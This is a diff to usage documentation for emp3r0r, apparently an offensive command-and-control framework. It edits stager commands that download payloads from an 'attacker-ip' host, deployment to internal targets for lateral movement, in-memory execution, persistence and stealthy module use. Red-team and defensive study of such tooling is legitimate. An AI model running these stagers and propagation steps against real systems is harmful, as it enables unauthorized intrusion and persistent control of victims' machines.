@@ -29,9 +29,10 @@ emp3r0r client --c2-port 12345 \
 
 > [!WARNING]
 > **Strict Build & Key Compatibility**: emp3r0r runtime compatibility strictly requires the **SAME BUILD** and **SAME KEYS**. Different builds (even with the same source code) or batches are **NOT compatible** with each other due to TOFU (Trust On First Use) and cryptographic route pinning.
-> * Always use the exact same C2 CWD (`~/.emp3r0r`) and build artifacts for a given campaign.
-> * Generate one agent for each target using the same server instance.
-> * **Single Execution (TOFU)**: Because an agent's identity is permanently pinned upon first connection, simply re-running the payload on a target later will be rejected by the server. If you need to execute an agent payload a second time (e.g., after it was killed), you must explicitly clear its pinned identity on the C2 first using the `forget_agent` command.
+>
+> - Always use the exact same C2 CWD (`~/.emp3r0r`) and build artifacts for a given campaign.
+> - Generate one agent for each target using the same server instance.
+> - **Single Execution (TOFU)**: Because an agent's identity is permanently pinned upon first connection, simply re-running the payload on a target later will be rejected by the server. If you need to execute an agent payload a second time (e.g., after it was killed), you must explicitly clear its pinned identity on the C2 first using the `forget_agent` command.
 
 Generate the agent from the console with explicit payload and transport flags.
 
@@ -128,7 +129,7 @@ For Linux targets, the **`shellcode_stager`** via memory execution is the gold s
 
 1.  **Preparation**: In the console, configure the `shellcode_stager`:
     ```bash
-    shellcode_stager --DOWNLOAD_HOST attacker-ip --DOWNLOAD_PORT 8080
+    shellcode_stager --DOWNLOAD_HOST attacker-ip --DOWNLOAD_PORT 8080 --DOWNLOAD_PATH / --DOWNLOAD_KEY my_secret_key --MODULE_PATH "" --DOWNLOADER_MODULE_PATH "" --LISTENER_TYPE HTTP
     ```
 2.  **Listener Setup**: Ensure a matching standalone listener is running (e.g., `emp3r0r-listener --type http --port 8080`).
 3.  **Deployment**: Transfer the stager (executable or `.so`) to the target.
@@ -161,7 +162,7 @@ For internal network propagation:
 
 ```bash
 # From emp3r0r console
-stager --DOWNLOAD_HOST <compromised-host-ip> --DOWNLOAD_PORT 8080 --DOWNLOAD_PATH / --DOWNLOAD_KEY my_secret_key --LISTENER_TYPE http
+shellcode_stager --DOWNLOAD_HOST attacker-ip --DOWNLOAD_PORT 8080 --DOWNLOAD_PATH / --DOWNLOAD_KEY my_secret_key --MODULE_PATH "" --DOWNLOADER_MODULE_PATH "" --LISTENER_TYPE HTTP
 ```
 
 3. Deploy the stager to additional internal targets, which will download from the compromised host
@@ -194,7 +195,7 @@ listener --action start --stager /tmp/agent --loader /tmp/loader.bin --port 8080
 
 - **In-Memory Helpers**:
   - Use `sysinfo` for a rapid system overview.
-  - Use the `mem://` prefix for memory-backed, encrypted file operations (e.g., `put local_file mem://secret`).
+  - Use the `mem://` prefix for memory-backed, encrypted file operations (e.g., `put --src local_file --dst mem:///secret`).
 - **Lateral Movement**: Use the `listener` module to serve stagers/payloads internally.
 - **Persistence**: Use the `get_persistence` module.
 - **BOF Modules**: Stealthily execute small, specialized tasks using **Linux/Windows BOFs**.
